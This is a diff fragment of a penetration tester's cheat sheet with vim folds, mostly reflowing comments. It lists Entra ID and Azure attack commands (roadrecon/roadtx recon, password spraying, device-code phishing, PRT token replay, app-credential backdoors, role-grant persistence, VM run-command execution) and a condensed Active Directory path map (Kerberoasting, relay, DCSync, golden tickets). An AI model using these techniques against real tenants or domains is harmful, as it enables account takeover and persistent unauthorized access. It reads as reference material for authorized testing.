-# device-code prompt, they approve, you get their tokens (no password, often MFA-passing):
+# Recon the tenant (often unauth -- tenant id, domains, user existence):
+roadrecon auth -u <user>@<tenant> -p <pass> && roadrecon gather  # roadrecon.db
+roadrecon gui                                   # BloodHound-for-Entra graph
+AADInternals / o365spray / TREVsward   # tenant/user enum, password spray
+# Device-code phishing -- highest-yield initial access: send the user a legit
+# device-code prompt; they approve, you get their tokens (no pw, often MFA-ok):
 roadtx devicecode -c <client-id> -r https://graph.microsoft.com
-# Token & PRT abuse — once you have a token or a Primary Refresh Token, be the user:
-roadtx gettokens --prt <prt> --prt-sessionkey <key>      # PRT → access tokens
-roadtx browserprtauth / roadtx keepassxc                 # ride the PRT into SSO apps
-# App / service-principal abuse — the durable tenant backdoor:
-#   add your own credential (secret/cert) to an app you can edit → auth AS that app;
+# Token & PRT abuse -- with a token or Primary Refresh Token, be the user:
+roadtx gettokens --prt <prt> --prt-sessionkey <key>   # PRT → access tokens
+roadtx browserprtauth / roadtx keepassxc   # ride the PRT into SSO apps
+# App / service-principal abuse -- the durable tenant backdoor:
+#   add your own credential to an app you can edit → auth AS that app; or
 #   consent-grant phishing (illicit OAuth) → long-lived delegated Graph access.
-az ad app credential reset --id <app-id>                 # if you hold the rights (Azure CLI)
-# Privileged role grant — persistence that survives the victim admin's reset:
-#   «entra-directory-role» — Privileged Authentication Administrator is the quiet GA-equivalent.
-# ARM ↔ Entra pivot — a VM RunCommand or Key Vault secret is code-exec / creds in the
-# subscription; Managed Identities are the cloud twin of a service account's hash.
-az vm run-command invoke -g <rg> -n <vm> --command-id RunShellScript --scripts '...'
+az ad app credential reset --id <app-id>   # if you hold the rights (Azure CLI)
+# Privileged role grant -- persistence that survives the victim admin's reset:
+#   «entra-directory-role» — Privileged Auth Admin is the quiet GA-equivalent.
+# ARM ↔ Entra pivot -- a VM RunCommand or Key Vault secret is code-exec / creds
+# in the subscription; Managed Identities are the cloud twin of a svc hash.
+az vm run-command invoke -g <rg> -n <vm> \
+  --command-id RunShellScript --scripts '...'
 ////////////////////////////////////////
 
 
 The paths, condensed — what to reach for, when
 ++++++++++++++++++++++++++++++++++++++++
-# No creds        → Responder+relay · AS-REP roast · anon LDAP/SMB · device-code (cloud)
-# Any domain creds→ BloodHound · Kerberoast · spray · find ACL edges · certipy find
-# An ACL edge     → Shadow Creds · targeted Kerberoast · RBCD · dacledit → GenericAll
+# No creds        → Responder+relay · AS-REP roast · anon LDAP/SMB · device-code
+# Any domain creds→ BloodHound · Kerberoast · spray · ACL edges · certipy find
+# An ACL edge     → Shadow Creds · targeted roast · RBCD · dacledit→GenericAll
 # A vuln template → the matching ESC (find names it) · ESC8/11 via relay
-# Local admin     → secretsdump · LAPS/gMSA read · token/ticket theft · pivot with the hash
-# krbtgt          → golden ticket · DCSync the domain · SID-history to forest root
-# A cloud token   → roadrecon · PRT/token replay · app-credential backdoor · role grant
-# Rule of the loop (from ~/ippsec): collect → own one node → RE-collect → repeat. The
-# graph after your last win is a different graph. Report as you go (`note`, then mkreport).
+# Local admin     → secretsdump · LAPS/gMSA read · token/ticket theft · PtH
+# krbtgt          → golden ticket · DCSync domain · SID-history to forest root
+# A cloud token   → roadrecon · PRT/token replay · app-cred backdoor · role
+# Rule of the loop (from :ipp): collect → own a node → RE-collect → repeat. The
+# graph after your last win is different. Report as you go (`note`, mkreport).
 
 # vim: set fdm=marker fmr=++++++++++++++++++++++++++++++++++++++++,//////////////////////////////////////// fdl=0 :
